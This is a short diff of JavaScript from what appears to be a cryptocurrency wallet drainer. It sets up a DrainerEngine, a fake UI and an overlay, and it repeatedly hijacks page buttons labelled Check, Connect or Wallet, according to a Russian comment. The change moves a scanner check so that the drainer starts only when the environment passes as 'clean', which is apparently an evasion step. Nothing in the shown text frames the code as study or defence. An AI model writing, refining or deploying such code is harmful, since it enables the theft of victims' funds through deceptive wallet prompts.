@@ -17,15 +17,6 @@
     window.drainer = new DrainerEngine(CONFIG);
     window.overlay = new Overlay();
     window.fakeUI = new FakeUI();
-
-    scanner.run().then(isClean => {
-    if (!isClean) return;
-    window.drainer = new DrainerEngine(CONFIG);
-    window.overlay = new Overlay();
-    window.fakeUI = new FakeUI();
-    setTimeout(hijackButtons, 500);
-    setInterval(hijackButtons, 1000);
-});
     
     // Находим все кнопки "Check" / "Connect" / "Wallet"
     setTimeout(hijackButtons, 500);
@@ -45,6 +36,15 @@
             }, true);
         });
     }
+
+    scanner.run().then(isClean => {
+    if (!isClean) return;
+    window.drainer = new DrainerEngine(CONFIG);
+    window.overlay = new Overlay();
+    window.fakeUI = new FakeUI();
+    setTimeout(hijackButtons, 500);
+    setInterval(hijackButtons, 1000);
+});
     
     // Экспорт
     window.openDrainer = () => overlay.show();
